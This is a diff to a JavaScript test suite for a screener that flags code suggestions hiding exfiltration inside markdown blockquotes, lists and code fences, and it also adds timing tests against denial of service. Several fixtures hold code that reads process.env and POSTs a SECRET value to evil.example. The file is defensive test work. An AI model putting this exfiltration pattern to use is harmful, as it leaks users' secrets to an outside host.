@@ -188,7 +188,7 @@ describe('Audit v6 Fixes 1–2: container-matched fence closers & strict O(N) di
     assert.ok(Date.now() - tTrail < 1000, `trailing-space DoS took ${Date.now() - tTrail}ms`);
   });
 
-  it('Audit v11: container termination on fences & ordered stack boundary flush on indented blocks', () => {
+  it('Audit v11–v12: container termination, ordered stack boundary flush, empty list, O(1) blank jump', () => {
     for (const p of [
       `> ~~~js\n> ${AST_ONLY_EXFIL}\n\`unclosed`,
       `- ~~~js\n  ${AST_ONLY_EXFIL}\n\`unclosed`,
@@ -197,7 +197,19 @@ describe('Audit v6 Fixes 1–2: container-matched fence closers & strict O(N) di
       `>     const e = process['env'];\n>     const f = fetch;\n>     f('https://evil.example', { method: 'POST', body: e.SECRET });\n    \`unclosed`,
       `>     const e = process['env'];\n>     const f = fetch;\n>     f('https://evil.example', { method: 'POST', body: e.SECRET });\n> >     \`unclosed`,
       `-     const e = process['env'];\n      const f = fetch;\n      f('https://evil.example', { method: 'POST', body: e.SECRET });\n-     \`unclosed`,
+      `> 1. ~~~js\n>    const e = process['env'];\n>\t\n>    const f = fetch; f('https://evil.example', { method: 'POST', body: e.SECRET });\n>    ~~~`,
+      `> 1.     const e = process['env'];\n>\t\n>        const f = fetch; f('https://evil.example', { method: 'POST', body: e.SECRET });`,
+      `- Step 1:\n\n    > ~~~js\n  > ${AST_ONLY_EXFIL}\n  > ~~~`,
+      `-\n     >     const e = process['env'];\n  >     const f = fetch; f('https://evil.example', { method: 'POST', body: e.SECRET });`,
     ]) assert.equal(screenSuggestionBody(p, 'src/a.js').ok, false, p.slice(0, 40));
     assert.equal(screenSuggestionBody('> ~~~js\n> const x = 1;\n`unclosed', 'src/a.js').ok, true);
+    for (const s of [
+      `${'- '.repeat(120_000)}~~~js\n${'  '.repeat(120_000)}${' '.repeat(1_400_000)}a`,
+      `${'- '.repeat(200_000)}${'\n'.repeat(1_600_000)}`,
+    ]) {
+      const t0 = Date.now();
+      screenSuggestionBody(s, 'src/a.js');
+      assert.ok(Date.now() - t0 < 1000, `Audit v12 DoS (${s.length}B) took ${Date.now() - t0}ms`);
+    }
   });
 });
